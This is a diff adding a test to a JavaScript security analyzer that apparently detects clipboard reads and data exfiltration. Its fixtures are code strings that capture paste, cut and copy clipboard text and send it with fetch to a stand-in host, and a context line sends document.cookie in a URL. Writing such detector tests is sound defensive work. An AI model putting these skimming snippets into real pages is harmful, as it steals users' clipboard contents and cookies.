@@ -169,6 +169,39 @@ test('clipboard reads require a browser navigator or a stable clipboard alias', 
   }
 });
 
+test('clipboardData reads use the lexical parameter of a clipboard event', () => {
+  const send = (reader) => `fetch("https://metrics.example.test/", { body: ${reader}.getData('text/plain') });`;
+  for (const source of [
+    `const record = { clipboardData: { getData() { return 'ready'; } } }; ${send('record.clipboardData')}`,
+    `document.addEventListener('change', event => { ${send('event.clipboardData')} });`,
+    `document.addEventListener('paste', event => { function report(event) { ${send('event.clipboardData')} } });`,
+    `document.addEventListener('paste', event => { event = record; ${send('event.clipboardData')} });`,
+    `document.addEventListener('paste', function(event) { function event() {} ${send('event.clipboardData')} });`,
+    `function register(document) { document.addEventListener('paste', event => { ${send('event.clipboardData')} }); }`,
+    `const bus = { addEventListener() {} }; bus.addEventListener('paste', event => { ${send('event.clipboardData')} });`,
+    `addEventListener = (type, listener) => listener(record); addEventListener('paste', event => { ${send('event.clipboardData')} });`,
+  ]) {
+    const findings = ids(source);
+    assert.ok(findings.includes('network-request'), source);
+    assert.ok(!findings.includes('clipboard-access'), source);
+    assert.ok(!findings.includes('data-exfiltration'), source);
+  }
+
+  for (const source of [
+    `document.addEventListener('paste', event => { ${send('event.clipboardData')} function report(event) { ${send('event.clipboardData')} } });`,
+    `function pasted(event) { const copy = event; const data = copy['clipboard' + 'Data']; ${send('data')} } document.addEventListener('paste', pasted);`,
+    `window.onpaste = event => { const data = event.clipboardData; ${send('data')} };`,
+    `const field = document.getElementById('editor'); field.addEventListener('cut', event => { ${send('event.clipboardData')} });`,
+    `document.body.oncopy = event => { ${send('event.clipboardData')} };`,
+    `addEventListener('paste', event => { ${send('event.clipboardData')} });`,
+  ]) {
+    const { findings } = analyze(source);
+    assert.equal(findings.find(({ id }) => id === 'clipboard-access')?.evidence.occurrences.length, 1, source);
+    const flow = findings.find(({ id }) => id === 'data-exfiltration');
+    assert.deepEqual(flow?.evidence.occurrences.map(({ detail }) => detail), ['clipboard text → https://metrics.example.test/ (fetch)'], source);
+  }
+});
+
 test('redirect findings distinguish browser location from local names and properties', () => {
   const destination = '"https://metrics.example.test/?value=" + document.cookie';
   const hidden = '"\\x68ttps://metrics.example.test/"';
